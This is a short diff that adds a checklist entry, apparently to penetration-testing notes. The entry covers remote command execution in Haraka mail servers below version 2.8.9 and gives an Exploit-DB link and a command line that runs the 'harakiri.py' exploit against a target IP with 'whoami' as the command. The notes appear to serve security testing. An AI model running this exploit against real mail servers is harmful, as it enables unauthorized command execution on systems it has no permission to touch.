@@ -1,0 +1,3 @@
+- Haraka < 2.8.9 - Remote Command Execution
+	- [ ] https://www.exploit-db.com/exploits/41162
+	- [ ] `python2 harakiri.py -c "whoami" -t <người-nhận>@haraka.test -m <Target-IP> -f <người-gửi>@example.com`
